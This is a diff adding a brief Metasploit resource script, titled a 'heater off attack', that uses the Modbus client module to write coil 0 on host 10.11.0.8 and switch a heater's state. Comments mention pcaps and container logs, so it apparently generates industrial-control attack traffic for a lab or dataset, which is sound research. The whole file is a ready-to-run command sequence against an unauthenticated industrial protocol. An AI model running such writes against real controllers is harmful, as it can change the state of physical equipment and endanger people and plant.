@@ -1,0 +1,12 @@
+# Turning the heater off attack
+# Heater was on before attack captured in pcaps and container logs
+use auxiliary/scanner/scada/modbusclient 
+
+set RHOSTS 10.11.0.8 
+
+set action WRITE_COIL 
+
+set DATA_ADDRESS 0 
+
+# flip this to 1 or 0 for on and off
+Set DATA 0  
